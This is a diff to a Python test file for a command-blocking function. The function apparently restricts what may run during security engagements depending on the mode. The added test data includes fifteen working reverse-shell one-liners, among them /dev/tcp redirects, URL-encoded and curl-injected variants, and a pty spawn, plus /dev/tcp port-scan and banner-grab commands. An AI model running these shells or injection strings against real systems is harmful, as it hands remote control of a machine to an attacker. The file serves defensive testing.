@@ -113,7 +113,50 @@ def test_state_changing_probes_blocked_only_in_read_only(command):
     assert engagement_block(command, "no_exploit") is None, command
 
 
-@pytest.mark.parametrize("command", BOTH + READ_ONLY_ONLY)
+DEV_TCP_SHELLS = [
+    "bash -i >& /dev/tcp/10.0.0.9/4444 0>&1",
+    "exec 3<>/dev/tcp/10.0.0.9/4444; sh -i <&3 >&3 2>&3",
+    "exec 5<>/dev/tcp/10.0.0.9/4444; cat <&5 | while read l; do $l 2>&5 >&5; done",
+    "0<&196;exec 196<>/dev/tcp/10.0.0.9/4444; sh <&196 >&196 2>&196",
+    "exec 3<>/dev/tcp/10.0.0.9/4444; /bin/sh -i 0<&3 1>&3 2>&3",
+    "/bin/bash -c '/bin/sh -i >& /dev/udp/10.0.0.9/53 0>&1'",
+    "exec 3<>/dev/tcp/10.0.0.9/4444; while read c; do eval \"$c\"; done <&3",
+    "cat < /dev/tcp/10.0.0.9/4444 | bash",
+    "exec 3<>/dev/tcp/10.0.0.9/4444; exec /bin/sh 0<&3 1>&3",
+    "nohup bash -c 'bash -i >& /dev/tcp/10.0.0.9/4444 0>&1' &",
+    "exec 3<>/dev/tcp/10.0.0.9/4444; python3 -c 'import pty; pty.spawn(\"/bin/sh\")' <&3 >&3",
+    "bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2F10.0.0.9%2F4444%200%3E%261",
+    "curl 'http://t.example/ping?ip=1%3Bexec%205%3C%3E%2Fdev%2Ftcp%2F10.0.0.9%2F4444%3Bsh%20%3C%265%20%3E%265'",
+    "curl \"http://t.example/ping?ip=1;bash -c 'bash -i >& /dev/tcp/10.0.0.9/4444 0>&1'\"",
+    "echo 'unbalanced; bash -i >& /dev/tcp/10.0.0.9/4444 0>&1",
+]
+
+
+@pytest.mark.parametrize("command", DEV_TCP_SHELLS)
+@pytest.mark.parametrize("mode", ["read_only", "no_exploit"])
+def test_dev_tcp_shells_are_blocked(command, mode):
+    assert engagement_block(command, mode) == "a reverse shell one-liner (/dev/tcp redirect)", command
+
+
+DEV_TCP_RECON = [
+    "exec 3<>/dev/tcp/10.0.0.5/22; head -c 64 <&3",
+    "timeout 2 bash -c 'echo > /dev/tcp/10.0.0.5/22' && echo open",
+    "cat < /dev/tcp/10.0.0.5/22",
+    "exec 3<>/dev/tcp/10.0.0.5/80; echo -e \"GET / HTTP/1.0\\r\\n\" >&3; cat <&3",
+    "echo -e \"GET / HTTP/1.0\\r\\n\" >&3; cat <&3",
+    "for p in 22 80 443; do timeout 1 bash -c \"echo > /dev/tcp/10.0.0.5/$p\" 2>/dev/null && echo \"$p open\"; done",
+    "timeout 3 cat < /dev/tcp/10.0.0.5/21 | head -n 1",
+    "exec 3<>/dev/tcp/10.0.0.5/80; printf 'HEAD / HTTP/1.0\\r\\n\\r\\n' >&3; timeout 3 cat <&3; exec 3>&-",
+]
+
+
+@pytest.mark.parametrize("command", DEV_TCP_RECON)
+@pytest.mark.parametrize("mode", ["read_only", "no_exploit"])
+def test_dev_tcp_banner_grabs_are_allowed(command, mode):
+    assert engagement_block(command, mode) is None, command
+
+
+@pytest.mark.parametrize("command", BOTH + READ_ONLY_ONLY + DEV_TCP_SHELLS)
 def test_full_mode_never_blocks(command):
     assert engagement_block(command, "full") is None
 
